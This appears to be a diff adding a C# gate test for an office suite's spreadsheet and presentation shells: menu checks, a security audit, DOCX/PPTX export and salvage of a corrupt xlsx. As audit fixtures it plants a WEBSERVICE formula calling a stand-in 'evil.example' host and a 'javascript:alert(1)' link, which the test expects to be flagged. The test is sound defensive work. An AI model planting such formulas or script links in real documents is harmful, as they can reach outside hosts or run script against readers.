@@ -2673,8 +2673,76 @@ class DocLayoutGate {
             "desktop DocShell.LoadFile automatically salvages corrupt docx");
     }
 
+    static void SheetAndPresShellEnterpriseWiring() {
+        // 1. 表格与演示菜单注册校验
+        MenuBarModel sheetMb = ShellMenus.BuildTableDefaults();
+        Check(sheetMb.FindItem(ShellCmd.FileExportDocx) != null
+            && sheetMb.FindItem(ShellCmd.FileExportPptx) != null
+            && sheetMb.FindItem(ShellCmd.ReviewSecurityAudit) != null,
+            "sheet menus expose enterprise docx/pptx export and security audit");
+        MenuBarModel presMb = PresMenus.BuildDefaults();
+        Check(presMb.FindItem(PresCmd.ExportDocx) != null
+            && presMb.FindItem(PresCmd.SecurityAudit) != null,
+            "pres menus expose enterprise docx export and security audit");
+
+        // 2. 表格壳安全审计 + 跨格式原子导出（DOCX & PPTX）
+        EditorDoc edoc = new EditorDoc();
+        Sheet? ws = edoc.wb.SheetAt(0);
+        if (ws == null) { Check(false, "sheet enterprise wiring missing sheet"); return; }
+        ws.SetCellText(0, 0, "项目");
+        ws.SetCellText(0, 1, "联系方式");
+        ws.SetCellText(1, 0, "Q4 汇报");
+        ws.SetCellText(1, 1, "13912345678");
+        ws.SetFormulaCore(2, 0, "WEBSERVICE(\"http://evil.example/a\")");
+        GridModel gm = new GridModel(edoc);
+        ShellCommandCenter scc = new ShellCommandCenter(edoc, gm);
+
+        CmdResult sAudit = scc.Run(ShellCmd.ReviewSecurityAudit, "");
+        Check(sAudit.ok && sAudit.status.Contains("1 项敏感数据") && sAudit.status.Contains("1 项安全威胁"),
+            "sheet security audit reports dlp and formula threat: " + sAudit.status);
+
+        string wbDocxOut = "build/gates/sheet-wired-export.docx";
+        CmdResult sDocx = scc.ExportDocxToPath(wbDocxOut);
+        Check(sDocx.ok && File.Exists(wbDocxOut), "sheet export docx succeeds: " + sDocx.status);
+        DocxReader dr = new DocxReader();
+        DocDocument? wbDoc = dr.Load(File.ReadAllBytes(wbDocxOut));
+        Check(wbDoc != null && wbDoc.blocks.Count >= 1, "sheet exported docx reloads cleanly");
+
+        string wbPptxOut = "build/gates/sheet-wired-export.pptx";
+        CmdResult sPptx = scc.ExportPptxToPath(wbPptxOut);
+        Check(sPptx.ok && File.Exists(wbPptxOut), "sheet export pptx succeeds: " + sPptx.status);
+        PptxReader pr = new PptxReader();
+        Presentation? wbPres = pr.Load(File.ReadAllBytes(wbPptxOut));
+        Check(wbPres != null && wbPres.slides.Count >= 1, "sheet exported pptx reloads cleanly");
+
+        // 3. EditorDoc.OpenFile 自动抢救损坏 .xlsx 文件
+        string damagedXlsxPath = "build/gates/sheet-damaged.xlsx";
+        byte[] damagedXlsxBytes = Encoding.GetBytes("PK\x03\x04corrupt<sst><si><t>表格抢救单元格</t></si><si><t>88600</t></si></sst>");
+        File.WriteAllBytes(damagedXlsxPath, damagedXlsxBytes);
+        EditorDoc salvagedDoc = EditorDoc.OpenFile(damagedXlsxPath);
+        Sheet? salvagedWs = salvagedDoc.wb.SheetAt(0);
+        Check(salvagedDoc.lastError == "" && salvagedDoc.salvagedOpen
+            && salvagedDoc.salvageSummary != "" && salvagedWs != null
+            && salvagedWs.GetCellValue(0, 0).text == "表格抢救单元格",
+            "EditorDoc.OpenFile automatically salvages corrupt xlsx");
+
+        // 4. 演示壳安全审计（DLP + 危险 URL）与 PPTX -> DOCX 原子导出
+        PresShell ps = new PresShell("");
+        ps.edit.AddTextBox(120000, 120000, 5000000, 800000, "联系手机 13800138000，危险链接 javascript:alert(1)");
+        ps.RunCommand(PresCmd.SecurityAudit);
+        Check(ps.statusText.Contains("1 项敏感数据") && ps.statusText.Contains("1 项安全威胁"),
+            "pres security audit reports dlp and unsafe url: " + ps.statusText);
+
+        string presDocxOut = "build/gates/pres-wired-export.docx";
+        CmdResult pDocx = ps.commands.ExportDocxToPath(ps.state, presDocxOut);
+        Check(pDocx.ok && File.Exists(presDocxOut), "pres export docx succeeds: " + pDocx.status);
+        DocDocument? presDoc = dr.Load(File.ReadAllBytes(presDocxOut));
+        Check(presDoc != null && presDoc.blocks.Count >= 1, "pres exported docx reloads cleanly");
+    }
+
     static int Main() {
         try {
+            SheetAndPresShellEnterpriseWiring();
             DesktopShellEnterpriseWiring();
             PowerLossAndCorruptFileRecovery();
             EnterpriseCollabOfflineConflictAndRollback();
